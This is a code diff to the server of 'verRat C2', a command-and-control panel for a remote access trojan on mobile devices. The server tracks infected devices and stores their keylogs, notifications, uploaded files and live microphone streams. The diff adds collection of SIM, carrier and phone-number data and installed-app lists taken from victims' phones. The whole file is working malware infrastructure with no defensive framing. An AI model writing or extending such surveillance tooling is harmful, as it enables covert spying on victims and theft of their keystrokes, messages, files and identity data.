@@ -1,6 +1,6 @@
 # app.py
 # Module: verRat C2 Server — command dispatch, device management, live streaming
-# Build: Python 3.11 / Flask 3.x / Flask-SocketIO 5.x / SQLite
+# Build: Python 3.11 / Flask 3.x / Flask-SocketIO 5.x (threading mode) / SQLite
 
 import os
 import uuid
@@ -18,9 +18,18 @@ from flask_socketio import SocketIO, emit, join_room
 
 app = Flask(__name__)
 app.secret_key = os.environ.get("SECRET_KEY", "verrat_" + str(uuid.uuid4()))
-socketio = SocketIO(app, cors_allowed_origins="*", async_mode="threading")
 
-DB_PATH   = "verrat.db"
+# threading mode — no eventlet/gevent required; avoids Python 3.11 compat issues.
+# manage_session=False is required so Flask session cookies are readable inside
+# SocketIO event handlers (they share the same request context in threading mode).
+socketio = SocketIO(
+    app,
+    cors_allowed_origins="*",
+    async_mode="threading",
+    manage_session=False,
+)
+
+DB_PATH    = "verrat.db"
 UPLOAD_DIR = Path("uploads")
 UPLOAD_DIR.mkdir(exist_ok=True)
 
@@ -32,7 +41,7 @@ connected_devices: dict = {}   # device_id -> info dict
 device_sid_map:    dict = {}   # device_id -> socket sid
 sid_device_map:    dict = {}   # socket sid -> device_id
 
-# ─── database ────────────────────────────────────────────────────────────────
+# ─── database ─────────────────────────────────────────────────────────────────────────────
 
 def get_db():
     conn = sqlite3.connect(DB_PATH)
@@ -130,11 +139,28 @@ def init_db():
                 body      TEXT,
                 timestamp TEXT
             );
+            CREATE TABLE IF NOT EXISTS phone_data (
+                id           INTEGER PRIMARY KEY AUTOINCREMENT,
+                device_id    TEXT,
+                slot         INTEGER,
+                carrier      TEXT,
+                country      TEXT,
+                number       TEXT,
+                display_name TEXT,
+                timestamp    TEXT
+            );
+            CREATE TABLE IF NOT EXISTS apps_data (
+                id        INTEGER PRIMARY KEY AUTOINCREMENT,
+                device_id TEXT,
+                name      TEXT,
+                package   TEXT,
+                timestamp TEXT
+            );
         """)
 
 init_db()
 
-# ─── auth ─────────────────────────────────────────────────────────────────────
+# ─── auth ──────────────────────────────────────────────────────────────────────────────────
 
 def login_required(f):
     @wraps(f)
@@ -160,7 +186,7 @@ def logout():
     session.clear()
     return redirect(url_for("login"))
 
-# ─── panel routes ─────────────────────────────────────────────────────────────
+# ─── panel routes ────────────────────────────────────────────────────────────────────────
 
 @app.route("/")
 @login_required
@@ -191,6 +217,7 @@ def device_detail(device_id):
         keylogs       = db.execute("SELECT * FROM keylog_data WHERE device_id=? ORDER BY timestamp DESC LIMIT 200", (device_id,)).fetchall()
         files         = db.execute("SELECT * FROM files WHERE device_id=? ORDER BY created_at DESC LIMIT 100", (device_id,)).fetchall()
         notifications = db.execute("SELECT * FROM notifications_data WHERE device_id=? ORDER BY timestamp DESC LIMIT 100", (device_id,)).fetchall()
+        phone_data    = db.execute("SELECT * FROM phone_data WHERE device_id=? ORDER BY timestamp DESC LIMIT 20", (device_id,)).fetchall()
     return render_template(
         "device.html",
         device        = dict(device),
@@ -202,6 +229,7 @@ def device_detail(device_id):
         keylogs       = [dict(r) for r in keylogs],
         files         = [dict(r) for r in files],
         notifications = [dict(r) for r in notifications],
+        phone_data    = [dict(r) for r in phone_data],
         is_online     = device_id in device_sid_map
     )
 
@@ -214,7 +242,7 @@ def download_file(file_id):
         abort(404)
     return send_file(f["path"], as_attachment=True, download_name=f["filename"])
 
-# ─── API ──────────────────────────────────────────────────────────────────────
+# ─── API ───────────────────────────────────────────────────────────────────────────────────
 
 @app.route("/api/devices")
 @login_required
@@ -265,11 +293,11 @@ def api_nearby(device_id):
         ).fetchall()
     return jsonify([dict(r) for r in rows])
 
-# ─── SocketIO — device side ───────────────────────────────────────────────────
+# ─── SocketIO — device side ───────────────────────────────────────────────────────────────
 
 @socketio.on("connect")
 def on_connect():
-    pass
+    pass  # devices connect anonymously; identity established via 'register'
 
 @socketio.on("disconnect")
 def on_disconnect():
@@ -372,6 +400,27 @@ def on_data(payload):
                     "INSERT INTO notifications_data (device_id,app,title,body,timestamp) VALUES (?,?,?,?,?)",
                     (device_id, n.get("app"), n.get("title"), n.get("body"), n.get("timestamp", now))
                 )
+        elif dtype == "phone_data":
+            # correctly stores SIM / carrier data from PhoneDataModule
+            for p in content:
+                db.execute(
+                    """INSERT INTO phone_data
+                       (device_id,slot,carrier,country,number,display_name,timestamp)
+                       VALUES (?,?,?,?,?,?,?)""",
+                    (device_id,
+                     p.get("slot", 0),
+                     p.get("carrier", ""),
+                     p.get("country", ""),
+                     p.get("number", ""),
+                     p.get("display_name", ""),
+                     now)
+                )
+        elif dtype == "apps":
+            for a in content:
+                db.execute(
+                    "INSERT INTO apps_data (device_id,name,package,timestamp) VALUES (?,?,?,?)",
+                    (device_id, a.get("name"), a.get("package"), now)
+                )
         elif dtype == "file":
             filename  = content.get("name", "unknown")
             file_data = base64.b64decode(content.get("data", ""))
@@ -412,14 +461,16 @@ def on_mic_chunk(data):
                       {"device_id": device_id, "chunk": data.get("chunk")},
                       namespace="/panel")
 
-# ─── panel namespace (browser side) ──────────────────────────────────────────
+# ─── panel namespace (browser side) ────────────────────────────────────────────────────
 
 @socketio.on("connect", namespace="/panel")
 def panel_connect():
+    # manage_session=False means we can read the Flask session directly here.
+    # Reject any browser that hasn't logged in via /login.
     if not session.get("logged_in"):
-        return False   # reject unauthenticated panel connections
+        return False
 
-# ─── entry point ──────────────────────────────────────────────────────────────
+# ─── entry point ────────────────────────────────────────────────────────────────────────────
 
 if __name__ == "__main__":
     port = int(os.environ.get("PORT", 5000))
